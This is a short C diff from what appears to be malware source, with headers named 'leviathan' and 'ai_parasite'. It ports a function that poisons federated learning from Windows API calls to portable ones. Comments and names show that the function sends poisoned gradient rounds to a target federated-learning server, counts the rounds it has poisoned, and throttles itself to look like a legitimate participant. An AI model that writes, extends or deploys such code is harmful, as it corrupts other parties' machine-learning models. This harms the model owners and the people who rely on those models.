@@ -5,6 +5,7 @@
  */
 
 #include "../include/leviathan.h"
+#include "../include/platform.h"
 #include "../include/ai_parasite.h"
 
 #define APE_FED_ROUNDS         1000
@@ -44,7 +45,7 @@ static void serialize_round(const float *grads, u32 n, FedRound *r) {
      * on the target FL server; this is the canonical form PyTorch Flower uses
      * for ParametersRes. */
     r->blob_len = n * sizeof(float);
-    r->gradient_blob = (u8 *)HeapAlloc(GetProcessHeap(), 0, r->blob_len);
+    r->gradient_blob = (u8 *)malloc(r->blob_len);
     if (!r->gradient_blob) { r->blob_len = 0; return; }
     memcpy(r->gradient_blob, grads, r->blob_len);
     r->round = ++g_fed_poison.rounds_poisoned;
@@ -86,13 +87,13 @@ void ape_poison_federated_learning(void) {
             /* recycle slot 0 as a ring buffer once we've filled the cache. */
             static u32 ring = 0;
             FedRound *slot = &g_rounds[ring++ % 64];
-            if (slot->gradient_blob) HeapFree(GetProcessHeap(), 0, slot->gradient_blob);
+            if (slot->gradient_blob) free(slot->gradient_blob);
             serialize_round(grads, APE_FED_PARAMS, slot);
             submit_round(slot);
         }
 
         /* pace: don't slam the aggregator, look like a real participant. */
-        Sleep(1000);
+        lv_plat_sleep_ms(1000);
     }
 }
 
